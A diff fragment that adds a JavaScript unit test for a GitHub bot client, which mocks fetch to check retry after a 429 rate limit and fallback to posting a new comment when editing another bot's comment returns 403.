+    baseCfg
+  );
+  assert.equal(branchCreations.length, 0);
+
+  // 5. [H-15] PATCH 403 cross-bot comment fallback to POST + transient 429/503 HTTP retry
+  const origFetchRetry = globalThis.fetch;
+  let getAttempts = 0;
+  let postedFallback = false;
+  try {
+    globalThis.fetch = async (input, init = {}) => {
+      const url = String(input);
+      const method = String(init.method || "GET").toUpperCase();
+      if (url.endsWith("/issues/99/comments?per_page=100") && method === "GET") {
+        getAttempts += 1;
+        if (getAttempts === 1) return new Response("rate limited", { status: 429, headers: { "retry-after": "0" } });
+        return new Response(
+          JSON.stringify([{ id: 555, body: "<!-- eggy-pr-guard -->\nold", user: { login: "eggysh[bot]", type: "Bot" } }]),
+          { status: 200 }
+        );
+      }
+      if (url.endsWith("/issues/comments/555") && method === "PATCH") {
+        return new Response(JSON.stringify({ message: "Resource not accessible by integration" }), { status: 403 });
+      }
+      if (url.endsWith("/issues/99/comments") && method === "POST") {
+        postedFallback = true;
+        return new Response(JSON.stringify({ id: 556 }), { status: 201 });
+      }
+      return new Response("{}", { status: 404 });
+    };
+    const client = createGitHubClient({
+      token: "ghs_retrytest0123456789",
+      repository: "eggysh/gitops",
+      timeoutMs: 2000,
+    });
+    const res = await client.upsertBotComment(99, "<!-- eggy-pr-guard -->", "updated");
+    assert.equal(getAttempts, 2);
+    assert.equal(postedFallback, true);
+    assert.equal(res?.id, 556);
+  } finally {
+    globalThis.fetch = origFetchRetry;
   }
 });
 
